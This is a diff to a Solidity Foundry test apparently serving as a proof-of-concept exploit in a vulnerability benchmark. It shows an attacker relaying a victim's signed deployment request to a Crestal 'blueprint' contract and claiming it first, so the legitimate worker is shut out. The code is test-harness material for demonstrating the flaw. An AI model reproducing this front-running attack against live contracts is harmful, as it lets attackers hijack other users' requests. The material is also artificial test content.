@@ -1,56 +1,77 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 
 contract Exploit_108_L13_r1 is ExhibitHarness {
-    address internal constant USER = address(0xBEEF);
-    address internal constant LEGIT_WORKER = address(0xCAFE);
-    address internal constant ATTACKER = address(0xA77AC);
-    bytes32 internal constant PROJ1 = bytes32(uint256(1));
-    bytes32 internal constant PROJ2 = bytes32(uint256(2));
+    uint256 private constant VICTIM_PK = 0xA11CE;
+    address private constant ATTACKER = address(0xA77AC);
+    address private constant DIRECT_USER = address(0xB0B);
 
-    function _setupPayment() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-        mockToken.mint(USER, 1000e18);
-        vm.prank(USER);
-        mockToken.approve(address(blueprint), type(uint256).max);
+    function _signDeployment(bytes32 pid, string memory proposal, string memory url)
+        private
+        view
+        returns (bytes memory sig)
+    {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, url);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(VICTIM_PK, digest);
+        sig = abi.encodePacked(r, s, v);
     }
 
-    function _createAgent(bytes32 pid) private returns (bytes32 req) {
-        vm.prank(USER);
-        req = blueprint.createAgentWithToken(pid, "proposal", address(0), "server", address(mockToken));
+    function _createDirectRequest(bytes32 pid, string memory proposal, string memory url)
+        private
+        returns (bytes32 req)
+    {
+        vm.prank(DIRECT_USER);
+        req = blueprint.createProjectIDAndDeploymentRequest(pid, proposal, url);
     }
 
-    function _claimData(bytes32 pid, bytes32 req) private pure returns (bytes memory) {
-        return abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, req);
+    function _relaySignedRequest(bytes32 pid, string memory proposal, string memory url)
+        private
+        returns (bytes32 req)
+    {
+        bytes memory sig = _signDeployment(pid, proposal, url);
+        vm.prank(ATTACKER);
+        req = blueprint.createProjectIDAndDeploymentRequestWithSig(pid, proposal, url, sig);
+    }
+
+    function _claimAs(address who, bytes32 pid, bytes32 req) private returns (bool) {
+        vm.prank(who);
+        return blueprint.submitDeploymentRequest(pid, req);
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_victim_signature", 1);
         _impact("cond_front_run", 1);
-        _setupPayment();
 
-        bytes32 req1 = _createAgent(PROJ1);
-        vm.prank(LEGIT_WORKER);
-        bool okBefore = _probe("legitClaim", address(blueprint), _claimData(PROJ1, req1));
-        assertTrue(okBefore, "legit claim before attack failed");
+        string memory proposal = "base64Proposal";
+        string memory url = "https://app.crestal.network";
 
-        vm.prank(ATTACKER);
-        blueprint.setWorkerPublicKey(hex"deadbeef");
-        address[] memory workers = blueprint.getWorkerAddresses();
-        bool found;
-        for (uint256 i; i < workers.length; i++) {
-            if (workers[i] == ATTACKER) found = true;
-        }
-        assertTrue(found, "attacker not in worker registry");
+        // Before: a fresh legitimate deployment request can be claimed by the legitimate worker.
+        bytes32 pidBefore = keccak256("before");
+        bytes32 reqBefore = _createDirectRequest(pidBefore, proposal, url);
+        bytes memory dataBefore =
+            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, pidBefore, reqBefore);
 
-        bytes32 req2 = _createAgent(PROJ2);
-        vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(PROJ2, req2);
+        vm.startPrank(workerAddress);
+        bool okBefore = _probe("claimDeploymentRequest", address(blueprint), dataBefore);
+        vm.stopPrank();
+        assertTrue(okBefore, "legit claim before should succeed");
 
-        vm.prank(LEGIT_WORKER);
-        bool okAfter = _probe("legitClaim", address(blueprint), _claimData(PROJ2, req2));
-        assertFalse(okAfter, "legit claim after attack should fail");
+        // Attack: relayer submits the victim's signed request and immediately claims it.
+        bytes32 pidAttack = keccak256("attack");
+        bytes32 reqAttack = _relaySignedRequest(pidAttack, proposal, url);
+        bool claimed = _claimAs(ATTACKER, pidAttack, reqAttack);
+        assertTrue(claimed, "attacker claim should succeed");
+
+        // After: the legitimate worker cannot claim the victim's fresh request.
+        bytes memory dataAfter =
+            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, pidAttack, reqAttack);
+
+        vm.startPrank(workerAddress);
+        bool okAfter = _probe("claimDeploymentRequest", address(blueprint), dataAfter);
+        vm.stopPrank();
+        assertFalse(okAfter, "legit claim after should be blocked");
     }
 }
